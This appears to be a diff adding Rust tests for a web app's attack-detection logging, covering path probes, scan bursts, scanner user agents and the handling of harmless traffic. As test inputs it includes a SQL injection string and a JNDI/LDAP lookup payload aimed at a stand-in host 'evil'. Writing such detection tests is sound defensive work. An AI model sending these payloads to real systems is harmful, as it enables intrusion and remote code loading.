@@ -1,0 +1,184 @@
+use app::models::{SecurityEvent, SecurityEventKind, User};
+use laravel::testing::prelude::*;
+
+const SQLI_QUERY: &str = "1'%20union%20select%201--";
+
+async fn attack_events() -> laravel::Result<Vec<SecurityEvent>> {
+    Ok(SecurityEvent::query()
+        .order_by(SecurityEvent::id.asc())
+        .get()
+        .await?
+        .into_iter()
+        .filter(|event| event.event.starts_with("attack."))
+        .collect())
+}
+
+async fn single_attack(kind: SecurityEventKind) -> laravel::Result<SecurityEvent> {
+    let mut events = attack_events().await?;
+    assert_eq!(events.len(), 1, "expected one attack event, got {events:?}");
+    let event = events.remove(0);
+    assert_eq!(event.event, kind.as_str());
+
+    Ok(event)
+}
+
+#[laravel::test]
+async fn probes_of_unknown_paths_are_recorded_with_request_context(app: Application) -> laravel::Result<()> {
+    let response = app.get("/.env").with_ip([203, 0, 113, 9]).await;
+    response.assert_not_found();
+
+    let event = single_attack(SecurityEventKind::AttackProbe).await?;
+    assert_eq!(event.subject.as_deref(), Some("/.env"));
+    assert_eq!(event.ip.as_deref(), Some("203.0.113.9"));
+    assert_eq!(event.metadata["rule"], json!("attack.probe"));
+    assert_eq!(event.metadata["matches"], json!(["attack.probe"]));
+    assert_eq!(event.metadata["location"], json!("path"));
+    assert_eq!(event.metadata["excerpt"], json!("/.env"));
+
+    let context = event.context.expect("request context stored");
+    assert_eq!(context.get("route"), None);
+    assert_eq!(context["method"], json!("GET"));
+    assert_eq!(context["request_id"].as_str(), response.header("x-request-id"));
+
+    Ok(())
+}
+
+#[laravel::test]
+async fn injection_in_the_query_string_is_recorded_without_changing_the_response(
+    app: Application,
+) -> laravel::Result<()> {
+    app.get(format!("/login?redirect={SQLI_QUERY}")).await.assert_ok();
+
+    let event = single_attack(SecurityEventKind::AttackSqli).await?;
+    assert_eq!(event.subject.as_deref(), Some("/login"));
+    assert_eq!(event.metadata["location"], json!("query"));
+
+    Ok(())
+}
+
+#[laravel::test]
+async fn only_the_offending_parameter_is_stored(app: Application) -> laravel::Result<()> {
+    app.get(format!("/?token=SECRET123&q={SQLI_QUERY}")).await.assert_ok();
+
+    let event = single_attack(SecurityEventKind::AttackSqli).await?;
+    let row = format!("{:?}{}{:?}", event.subject, event.metadata, event.context);
+    assert!(!row.contains("SECRET123"), "{row}");
+
+    Ok(())
+}
+
+#[laravel::test]
+async fn injection_in_the_user_agent_is_recorded(app: Application) -> laravel::Result<()> {
+    app.get("/login")
+        .header("user-agent", "${jndi:ldap://evil/a}")
+        .await
+        .assert_ok();
+
+    let event = single_attack(SecurityEventKind::AttackTemplateInjection).await?;
+    assert_eq!(event.metadata["location"], json!("user_agent"));
+
+    Ok(())
+}
+
+#[laravel::test]
+async fn scanner_user_agents_are_recorded(app: Application) -> laravel::Result<()> {
+    app.get("/login").header("user-agent", "sqlmap/1.7").await.assert_ok();
+
+    single_attack(SecurityEventKind::AttackScanner).await?;
+
+    Ok(())
+}
+
+fn app_with_low_scan_thresholds() -> Application {
+    app::testing::configure()
+        .with_envs([
+            ("SECURITY_SPIKE_THRESHOLD", "3"),
+            ("SECURITY_SCAN_THRESHOLD", "5"),
+            ("SECURITY_SCAN_WINDOW_MINUTES", "5"),
+        ])
+        .create()
+}
+
+#[laravel::test(app = app_with_low_scan_thresholds)]
+async fn a_burst_of_missing_paths_is_one_scan_and_capped_probes_per_network(app: Application) -> laravel::Result<()> {
+    let count = |kind: SecurityEventKind| {
+        SecurityEvent::query()
+            .filter(SecurityEvent::event.eq(kind.as_str()))
+            .count()
+    };
+
+    for (ip, bursts) in [([203, 0, 113, 9], 1), ([198, 51, 100, 7], 2)] {
+        for i in 0..5 {
+            for path in [
+                format!("/.env-{i}"),
+                format!("/wp-admin/{i}"),
+                format!("/old/{i}.php"),
+                format!("/missing/{i}"),
+            ] {
+                app.get(path).with_ip(ip).await.assert_not_found();
+            }
+        }
+
+        assert_eq!(count(SecurityEventKind::AttackProbe).await?, 3 * bursts);
+        assert_eq!(count(SecurityEventKind::AttackScan).await?, bursts);
+    }
+
+    let scan = SecurityEvent::first_where(SecurityEvent::event.eq(SecurityEventKind::AttackScan.as_str()))
+        .await?
+        .expect("attack.scan event recorded");
+    assert_eq!(scan.subject.as_deref(), Some("203.0.113.9"));
+    assert_eq!(scan.metadata, json!({ "not_found_count": 6, "window_minutes": 5 }));
+
+    Ok(())
+}
+
+fn app_with_scan_detection_off() -> Application {
+    app::testing::configure()
+        .with_env("SECURITY_SCAN_THRESHOLD", "0")
+        .create()
+}
+
+#[laravel::test(app = app_with_scan_detection_off)]
+async fn a_zero_scan_threshold_turns_scan_detection_off(app: Application) -> laravel::Result<()> {
+    for i in 0..30 {
+        app.get(format!("/missing/{i}")).await.assert_not_found();
+    }
+
+    assert!(attack_events().await?.is_empty());
+
+    Ok(())
+}
+
+#[laravel::test]
+async fn ordinary_traffic_records_no_attack_events(app: Application) -> laravel::Result<()> {
+    let user = User::factory().create().await?;
+    let admin = User::factory().admin().create().await?;
+
+    app.get("/").await.assert_ok();
+    app.get("/login").await.assert_ok();
+    app.get("/up").await.assert_ok();
+    let stale = app.get("/dashboard").header("x-inertia", "true").acting_as(&user).await;
+    app.get("/dashboard")
+        .header("x-inertia", "true")
+        .header(
+            "x-inertia-version",
+            stale.header("x-inertia-version").unwrap_or_default(),
+        )
+        .acting_as(&user)
+        .await
+        .assert_ok();
+    app.get("/security?search=union").acting_as(&admin).await.assert_ok();
+    app.get("/security?search=o'brien").acting_as(&admin).await.assert_ok();
+    app.get("/login")
+        .header(
+            "user-agent",
+            "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+        )
+        .await
+        .assert_ok();
+
+    let events = attack_events().await?;
+    assert!(events.is_empty(), "{events:?}");
+
+    Ok(())
+}
